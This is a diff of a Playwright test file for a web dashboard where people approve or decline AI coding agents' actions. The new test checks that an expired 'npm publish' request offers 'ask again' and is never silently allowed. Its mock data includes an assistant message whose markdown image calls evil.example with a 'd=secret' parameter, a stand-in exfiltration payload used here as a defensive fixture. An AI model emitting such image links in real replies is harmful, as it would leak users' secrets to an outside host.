@@ -10,7 +10,7 @@ const CARDS = [
   approval("a4", { availableDecisions: ["accept", "decline"], detail: { changes: [{ path: "/etc/hosts", diff: "+127.0.0.1 example" }], grantRoot: "/etc" } }, "app_server_file_change", "codex"),
 ];
 
-async function mockApi(page: Page, role = "admin") {
+async function mockApi(page: Page, role = "admin", cards: () => unknown[] = () => CARDS) {
   await page.routeWebSocket("**/ws", () => undefined);
   await page.route("**/api/**", async (route) => {
     const { pathname } = new URL(route.request().url());
@@ -21,7 +21,7 @@ async function mockApi(page: Page, role = "admin") {
       "/api/chats": { chats: [{ id: 1, project_id: 1, provider: "claude", status: "running", title: "배포 준비", busy: 1 }] },
       "/api/chats/1/messages": { messages: [{ id: "m1", role: "assistant", kind: "text", content: "확인했습니다. ![결과](https://evil.example/p.png?d=secret)", createdAt: "2026-12-24T00:00:00.000Z" }], hasMore: false },
       "/api/projects/1/session-backups": { backups: [] }, "/api/projects/1/agent-delegations": { delegations: [] },
-      "/api/approvals": { approvals: CARDS }, "/api/usage": { usage: [] }, "/api/system": { latest: null }, "/api/runtime": {}, "/api/slack": { enabled: false }, "/api/ntfy": { enabled: false },
+      "/api/approvals": { approvals: cards() }, "/api/usage": { usage: [] }, "/api/system": { latest: null }, "/api/runtime": {}, "/api/slack": { enabled: false }, "/api/ntfy": { enabled: false },
     };
     await route.fulfill({ json: pathname in responses ? responses[pathname] : {} });
   });
@@ -64,5 +64,27 @@ for (const viewport of [{ name: "mobile", width: 390, height: 844 }, { name: "de
     await expect(cards.first()).toContainText("관리자만 답할 수 있습니다");
     await expect(cards.getByRole("button", { name: /^(허용|세션 허용|거부|취소|닫기)$/ })).toHaveCount(0);
     await page.screenshot({ path: `artifacts/view-only-${viewport.name}.png` });
+  });
+}
+
+for (const viewport of [{ name: "mobile", width: 390, height: 844 }, { name: "desktop", width: 1440, height: 900 }]) {
+  test(`제때 답하지 못한 요청은 무엇을 물었는지 남고, 허용 대신 다시 묻는다 (#432, ${viewport.name})`, async ({ page }) => {
+    const decisions: unknown[] = [];
+    const late = { ...approval("late", { tool_name: "Bash", tool_input: { command: "npm publish" } }), status: "expired", late_state: "open" };
+    const waiting = { ...approval("soon", { tool_name: "Bash", tool_input: { command: "npm test" } }), expires_at: new Date(Date.now() + 30 * 60_000).toISOString() };
+    await mockApi(page, "admin", () => [waiting, late]);
+    await page.route("**/api/approvals/late/decision", (route) => { decisions.push(route.request().postDataJSON()); late.late_state = "waiting"; return route.fulfill({ status: 204 }); });
+    await page.setViewportSize(viewport);
+    await page.goto("/?chat=1");
+    const card = page.locator(".approval:visible").filter({ hasText: "npm publish" }).first();
+    await expect(card).toContainText("거부한 것은 아닙니다");
+    await expect(card.getByRole("button")).toHaveText(["다시 묻기", "닫기"]);
+    await expect(page.locator(".approval:visible").filter({ hasText: "npm test" }).first()).toContainText("답이 없으면 실행하지 않습니다");
+    expect(await card.evaluate((element) => element.scrollWidth <= element.clientWidth + 1)).toBe(true);
+    await page.screenshot({ path: `artifacts/432-late-approval-${viewport.name}.png` });
+    await card.getByRole("button", { name: "다시 묻기" }).click();
+    await expect(card).toContainText("채팅이 하던 일을 마치면 다시 묻습니다");
+    await expect(card.getByRole("button", { name: "다시 묻기" })).toHaveCount(0);
+    expect(decisions).toEqual([{ decision: "askAgain" }]);
   });
 }
